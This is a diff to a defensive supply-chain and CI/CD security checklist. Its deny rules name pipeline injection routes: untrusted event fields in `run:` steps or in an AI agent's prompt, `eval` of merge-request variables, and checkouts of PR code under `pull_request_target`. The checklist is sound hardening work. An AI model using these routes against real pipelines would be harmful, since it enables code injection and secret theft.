 - [ ] Dependency confusion: internal names scoped and bound per scope/registry (`.npmrc` `@scope:registry`, uv `explicit` index, Poetry `explicit`, NuGet source mapping, Gradle `exclusiveContent`); no `--extra-index-url`; public names reserved.
 - [ ] New dependency names checked for typosquats, age, maintainer changes, `MAL-` advisories.
+- [ ] Lockfile diffs checked for new, unused transitive packages and for a changed commit under an unchanged version.
+- [ ] Files that editors, agents, dev containers, shells and git hooks run by themselves are read, needed and under CODEOWNERS; no endpoint override or auto-approval in shared settings; no hidden characters (§2.6).
+- [ ] Build-time code of new dependencies reviewed (§2.7); downloads checksum-verified; published packages have a file list (§2.8).
 - [ ] SCA (npm audit / pip-audit / osv-scanner / trivy / grype / govulncheck / cargo audit) gated in CI; `npm audit signatures` passes.
 - [ ] Dependabot/Renovate covers app deps, `github-actions`, and `docker`.
 
@@ -482,17 +562,19 @@ Rulesets/branch protection on default **and release** branches and tags: require
 - [ ] SBOM (CycloneDX/SPDX) per release.
 - [ ] Provenance (SLSA Build L2+, ideally L3) generated *and verified* at deploy with identity+issuer pinned.
 - [ ] Trusted publishing / registry OIDC scoped to one workflow file + protected environment; no long-lived `NPM_TOKEN`/`PYPI_TOKEN`.
+- [ ] The publish job only downloads and publishes: no install, build, test or cache restore next to `id-token: write`; the registry refuses old tokens.
 - [ ] Release job does not restore caches or artifacts written by untrusted triggers.
 - [ ] Scorecard run; Dangerous-Workflow, Token-Permissions, Pinned-Dependencies, Branch-Protection reviewed.
 
 **Pipelines**
 - [ ] No `pull_request_target`/`workflow_run`/`issue_comment`/`repository_dispatch` job that checks out or executes PR code; no `allow-unsafe-pr-checkout`.
-- [ ] No `${{ github.event.* }}`/`head_ref`/`inputs.*` in `run:` or `github-script`; GitLab: no `eval` of `$CI_MERGE_REQUEST_*`.
-- [ ] Every `uses:` pinned to full SHA from upstream; `actions/checkout` at/after v4.4.0/v5.1.0/v6.1.0/v7; images by digest; GitLab `include:` pinned.
+- [ ] No `${{ github.event.* }}`/`head_ref`/`inputs.*` in `run:` or `github-script` (composite actions included), nor in an AI agent's prompt; GitLab: no `eval` of `$CI_MERGE_REQUEST_*`.
+- [ ] Every `uses:` pinned to full SHA from upstream (checked to be no fork commit) or covered by `actions.lock`; `actions/checkout` at/after v4.4.0/v5.1.0/v6.1.0/v7; images by digest; GitLab `include:` pinned.
 - [ ] Workflow-level `permissions: {}` or `contents: read`; per-job minimum; `id-token: write` only on deploy job; `persist-credentials: false`.
-- [ ] OIDC `sub` pinned to repo + environment/ref; `aud` checked; no wildcards.
+- [ ] OIDC `sub` pinned to repo + environment/ref; `aud` checked; no wildcards; owner and repo IDs in the subject where the repo sends them.
 - [ ] No self-hosted runners on public repos; ephemeral/JIT; trusted and untrusted separated; egress restricted.
 - [ ] Comment bots check real permission via API and pin head SHA.
+- [ ] AI agents in CI: started only by people with write access, read-only token, no secrets, output written by a separate job (§7.10). No untrusted text in `$GITHUB_ENV`/`$GITHUB_PATH`/`$GITHUB_OUTPUT`; no `secrets: inherit` or `github.actor` bot checks (§7.11).
 - [ ] Secrets: environment-scoped, one secret per value, never echoed; no static cloud keys.
 - [ ] Branch protection/rulesets on default and release branches; CODEOWNERS on workflows and lockfiles; deploy environments require reviewers.
 - [ ] Audit-log streaming; alerts on new workflow files and secret changes.
